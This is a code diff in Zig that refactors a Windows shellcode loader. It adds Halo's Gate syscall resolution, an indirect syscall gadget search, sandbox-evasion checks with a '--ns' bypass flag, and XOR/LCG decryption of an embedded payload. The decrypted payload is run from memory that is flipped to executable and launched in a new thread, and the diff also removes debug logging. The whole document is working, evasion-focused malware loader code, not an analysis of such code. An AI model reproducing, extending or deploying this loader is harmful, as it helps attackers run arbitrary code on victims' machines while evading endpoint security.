@@ -158,6 +158,7 @@ fn read_ssn(func: ?[*]const u8) ?u16 {
 
 fn syscall_Alloc(
     ssn: u16,
+    gadget: usize,
     process: ?*anyopaque,
     base: *?*anyopaque,
     zero_bits: usize,
@@ -167,140 +168,164 @@ fn syscall_Alloc(
 ) i32 {
     return asm volatile (
         \\ subq $0x38, %%rsp
-        \\ movq %[a5], 0x28(%%rsp)
-        \\ movq %[a6], 0x30(%%rsp)
+        \\ movq %[a5], 0x20(%%rsp)
+        \\ movq %[a6], 0x28(%%rsp)
         \\ movq %%rcx, %%r10
-        \\ syscall
+        \\ movq %[ssn], %%rax
+        \\ callq *%[target]
         \\ addq $0x38, %%rsp
         : [ret] "={eax}" (-> i32),
-        : [ssn] "{eax}" (@as(u32, ssn)),
-          [rcx] "{rcx}" (@intFromPtr(process)),
-          [rdx] "{rdx}" (@intFromPtr(base)),
+        : [ssn] "r" (@as(u64, ssn)),
+          [rcx] "{rcx}" (process),
+          [rdx] "{rdx}" (base),
           [r8] "{r8}" (zero_bits),
-          [r9] "{r9}" (@intFromPtr(size)),
-          [a5] "r" (@as(usize, alloc_type)),
-          [a6] "r" (@as(usize, protect)),
+          [r9] "{r9}" (size),
+          [a5] "r" (@as(u64, alloc_type)),
+          [a6] "r" (@as(u64, protect)),
+          [target] "r" (gadget),
         : .{ .r10 = true, .r11 = true, .memory = true });
 }
 
-pub fn main() void {
-    dbg("Starting loader...", .{});
-    var arena_impl = std.heap.ArenaAllocator.init(std.heap.page_allocator);
-    defer arena_impl.deinit();
-    const arena = arena_impl.allocator();
+fn HalosGate(func_addr: [*]const u8) ?u16 {
+    if (read_ssn(func_addr)) |ssn| return ssn;
 
-    const pLL: *const fn ([*:0]const u16) callconv(WINAPI) ?windows.HANDLE = @ptrCast(resolveAPI(H_KERNEL32, additiveHash("LoadLibraryW")) orelse {
-        dbg("Failed to resolve LoadLibraryW", .{});
-        return;
-    });
+    const distance: u16 = 32;
+    var i: u16 = 1;
 
-    _ = pLL(std.unicode.utf8ToUtf16LeStringLiteral("shell32.dll"));
-    _ = pLL(std.unicode.utf8ToUtf16LeStringLiteral("user32.dll"));
-    dbg("Required DLLs loaded", .{});
+    while (i <= 500) : (i += 1) {
+        if (read_ssn(func_addr + i * distance)) |ssn| {
+            return ssn - i;
+        }
+        if (read_ssn(func_addr - i * distance)) |ssn| {
+            return ssn + i;
+        }
+    }
+    return null;
+}
 
-    const pG_CMD: G_CMD = @ptrCast(resolveAPI(H_KERNEL32, H_GETCOMMANDLINEW) orelse return);
-    const pC_ARGV: C_ARGV = @ptrCast(resolveAPI(H_SHELL32, H_COMMANDLINETOARGVW) orelse return);
-    const pL_FREE: L_FREE = @ptrCast(resolveAPI(H_KERNEL32, H_LOCALFREE) orelse return);
+fn findSyscallGadget(func_addr: [*]const u8) ?usize {
+    var i: usize = 0;
+    while (i < 50) : (i += 1) {
+        if (func_addr[i] == 0x0F and func_addr[i + 1] == 0x05) {
+            return @intFromPtr(func_addr + i);
+        }
+    }
+    return null;
+}
+
+fn bypassSandbox(allocator: std.mem.Allocator) bool {
+    const pG_CMD: G_CMD = @ptrCast(resolveAPI(H_KERNEL32, H_GETCOMMANDLINEW) orelse return false);
+    const pC_ARGV: C_ARGV = @ptrCast(resolveAPI(H_SHELL32, H_COMMANDLINETOARGVW) orelse return false);
+    const pL_FREE: L_FREE = @ptrCast(resolveAPI(H_KERNEL32, H_LOCALFREE) orelse return false);
 
     const cmd_line = pG_CMD();
     var argc: c_int = 0;
-    const argv = pC_ARGV(cmd_line, &argc) orelse return;
+    const argv = pC_ARGV(cmd_line, &argc) orelse return false;
     defer _ = pL_FREE(@ptrCast(argv));
-    dbg("Number of arguments: {d}", .{argc});
 
-    var skip_sandbox = false;
+    var skip = false;
     for (0..@intCast(argc)) |i| {
         const arg = std.mem.span(argv[i].?);
-        if (arg.len == 12 and arg[0] == '-' and arg[1] == '-' and arg[2] == 'n' and arg[5] == 's') skip_sandbox = true;
+        if (std.mem.eql(u16, arg, std.unicode.utf8ToUtf16LeStringLiteral("--ns"))) {
+            skip = true;
+            break;
+        }
     }
+    if (skip) return true;
 
-    if (!skip_sandbox) {
-        const pGSI: G_S_INFO = @ptrCast(resolveAPI(H_KERNEL32, H_GETSYSTEMINFO) orelse return);
-        const pGMS: G_M_STAT = @ptrCast(resolveAPI(H_KERNEL32, H_GLOBALMEMORYSTATUSEX) orelse return);
-        const pGDF: G_D_FREE = @ptrCast(resolveAPI(H_KERNEL32, H_GETDISKFREESPACEEXW) orelse return);
-        const pGTC: G_TICK = @ptrCast(resolveAPI(H_KERNEL32, H_GETTICKCOUNT64) orelse return);
+    const pGSI: G_S_INFO = @ptrCast(resolveAPI(H_KERNEL32, H_GETSYSTEMINFO) orelse return false);
+    const pGMS: G_M_STAT = @ptrCast(resolveAPI(H_KERNEL32, H_GLOBALMEMORYSTATUSEX) orelse return false);
+    const pGDF: G_D_FREE = @ptrCast(resolveAPI(H_KERNEL32, H_GETDISKFREESPACEEXW) orelse return false);
+    const pGTC: G_TICK = @ptrCast(resolveAPI(H_KERNEL32, H_GETTICKCOUNT64) orelse return false);
 
-        var si: SYSTEM_INFO = undefined;
-        pGSI(&si);
-        if (si.dwNumberOfProcessors < 4) return;
-        var ms: MEMORYSTATUSEX = undefined;
-        ms.dwLength = @sizeOf(MEMORYSTATUSEX);
-        if (pGMS(&ms) != 0 and ms.ullTotalPhys < 4 * 1024 * 1024 * 1024) return;
-        var td: u64 = 0;
-        if (pGDF(null, null, &td, null) != 0 and td < 60 * 1024 * 1024 * 1024) return;
-        if (pGTC() < 30 * 60 * 1000) return;
-    }
+    var si: SYSTEM_INFO = undefined;
+    pGSI(&si);
+    if (si.dwNumberOfProcessors < 4) return false;
 
-    const RAW_XOR_PAYLOAD = @embedFile("loader_xor.enc");
-    const shellcode_len = RAW_XOR_PAYLOAD.len / 9;
+    var ms: MEMORYSTATUSEX = undefined;
+    ms.dwLength = @sizeOf(MEMORYSTATUSEX);
+    if (pGMS(&ms) != 0 and ms.ullTotalPhys < 4 * 1024 * 1024 * 1024) return false;
 
-    const pNtAlloc = resolveAPI(H_NTDLL, H_NTALLOCATEVIRTUALMEMORY) orelse {
-        dbg("Failed to resolve NtAllocateVirtualMemory", .{});
-        return;
-    };
-    const ssn_alloc = read_ssn(@ptrCast(pNtAlloc)) orelse {
-        dbg("Failed to read SSN for NtAllocateVirtualMemory", .{});
-        return;
-    };
-    dbg("NtAllocateVirtualMemory SSN: 0x{X}", .{ssn_alloc});
+    var td: u64 = 0;
+    if (pGDF(null, null, &td, null) != 0 and td < 60 * 1024 * 1024 * 1024) return false;
+    if (pGTC() < 30 * 60 * 1000) return false;
 
-    var addr: ?*anyopaque = @ptrFromInt(0); // NtAllocateVirtualMemory expects *PVOID for BaseAddress. 0 means let OS choose.
-    var size: usize = shellcode_len;
-    // NtAllocateVirtualMemory(ProcessHandle, BaseAddress, ZeroBits, RegionSize, AllocationType, Protect)
-    const status = syscall_Alloc(
-        ssn_alloc,
-        @as(?*anyopaque, @ptrFromInt(0xFFFFFFFFFFFFFFFF)), // Current process handle
-        &addr,
-        0,
-        &size,
-        MEM_COMMIT | MEM_RESERVE,
-        PAGE_READWRITE,
-    );
-    if (status != 0) {
-        dbg("NtAllocateVirtualMemory failed with status: 0x{X}", .{@as(u32, @bitCast(status))});
-        return;
-    }
-    dbg("Memory allocated at: {?p}", .{addr});
-    const dest = @as([*]u8, @ptrCast(addr.?))[0..shellcode_len];
+    _ = allocator;
+    return true;
+}
 
-    const temp = arena.alloc(u8, RAW_XOR_PAYLOAD.len) catch return;
+fn processPayload(allocator: std.mem.Allocator, encrypted: []const u8, dest: []u8) !void {
+    const temp = try allocator.alloc(u8, encrypted.len);
+    defer allocator.free(temp);
+
     const XOR_KEY = [_]u8{ 0xDE, 0xAD, 0xBE, 0xEF, 0x13, 0x37 };
-    for (RAW_XOR_PAYLOAD, 0..) |b, i| temp[i] = b ^ XOR_KEY[i % XOR_KEY.len];
+    for (encrypted, 0..) |b, i| temp[i] = b ^ XOR_KEY[i % XOR_KEY.len];
+
     reassembleInto(temp, dest);
-    arena.free(temp);
 
     var lcg = @as(u32, 0x1337BEEF);
     for (dest, 0..) |b, i| {
         lcg = lcg *% 1103515245 +% 12345;
         dest[i] = b ^ @as(u8, @truncate(lcg));
     }
-    dbg("Payload decrypted and reassembled", .{});
-    if (comptime is_debug) {
-        dbg("Shellcode prefix: {X} {X} {X} {X} {X} {X} {X} {X}", .{
-            dest[0], dest[1], dest[2], dest[3],
-            dest[4], dest[5], dest[6], dest[7],
-        });
-    }
+}
 
+fn allocateMemoryIndirect(size: usize) ?*anyopaque {
+    const pNtAlloc = resolveAPI(H_NTDLL, H_NTALLOCATEVIRTUALMEMORY) orelse return null;
+    const ssn = HalosGate(@ptrCast(pNtAlloc)) orelse return null;
+    const gadget = findSyscallGadget(@ptrCast(pNtAlloc)) orelse return null;
+
+    var addr: ?*anyopaque = null;
+    var region_size: usize = size;
+
+    const status = syscall_Alloc(
+        ssn,
+        gadget,
+        @as(?*anyopaque, @ptrFromInt(0xFFFFFFFFFFFFFFFF)),
+        &addr,
+        0,
+        &region_size,
+        MEM_COMMIT | MEM_RESERVE,
+        PAGE_READWRITE,
+    );
+
+    return if (status == 0) addr else null;
+}
+
+fn launchShellcode(address: *anyopaque, size: usize) void {
     const pVP: V_PROT = @ptrCast(resolveAPI(H_KERNEL32, H_VIRTUALPROTECT) orelse return);
-    var old: u32 = 0;
-    const vp_status = pVP(addr.?, shellcode_len, PAGE_EXECUTE_READ, &old);
-    if (vp_status == 0) {
-        dbg("VirtualProtect failed", .{});
-        return;
-    }
-    dbg("Memory protection changed to RX", .{});
-
     const pCT: C_THREAD = @ptrCast(resolveAPI(H_KERNEL32, H_CREATETHREAD) orelse return);
-    if (pCT(null, 0, addr.?, null, 0, null)) |h| {
-        dbg("Thread created, waiting...", .{});
-        const pWF: W_OBJECT = @ptrCast(resolveAPI(H_KERNEL32, H_WAITFORSINGLEOBJECT) orelse return);
-        const pCH: C_HANDLE = @ptrCast(resolveAPI(H_KERNEL32, H_CLOSEHANDLE) orelse return);
+    const pWF: W_OBJECT = @ptrCast(resolveAPI(H_KERNEL32, H_WAITFORSINGLEOBJECT) orelse return);
+    const pCH: C_HANDLE = @ptrCast(resolveAPI(H_KERNEL32, H_CLOSEHANDLE) orelse return);
+
+    var old: u32 = 0;
+    if (pVP(address, size, PAGE_EXECUTE_READ, &old) == 0) return;
+
+    if (pCT(null, 0, address, null, 0, null)) |h| {
         _ = pWF(h, 0xFFFFFFFF);
         _ = pCH(h);
-        dbg("Thread finished", .{});
-    } else {
-        dbg("CreateThread failed", .{});
     }
+}
+
+pub fn main() void {
+    var arena_impl = std.heap.ArenaAllocator.init(std.heap.page_allocator);
+    defer arena_impl.deinit();
+    const arena = arena_impl.allocator();
+
+    const pLL: *const fn ([*:0]const u16) callconv(WINAPI) ?windows.HANDLE = @ptrCast(resolveAPI(H_KERNEL32, additiveHash("LoadLibraryW")) orelse return);
+    _ = pLL(std.unicode.utf8ToUtf16LeStringLiteral("shell32.dll"));
+    _ = pLL(std.unicode.utf8ToUtf16LeStringLiteral("user32.dll"));
+
+    if (!bypassSandbox(arena)) return;
+
+    const RAW_XOR_PAYLOAD = @embedFile("loader_xor.enc");
+    const shellcode_len = RAW_XOR_PAYLOAD.len / 9;
+
+    const addr = allocateMemoryIndirect(shellcode_len) orelse return;
+    const dest = @as([*]u8, @ptrCast(addr))[0..shellcode_len];
+
+    processPayload(arena, RAW_XOR_PAYLOAD, dest) catch return;
+
+    launchShellcode(addr, shellcode_len);
     @memset(dest, 0);
 }
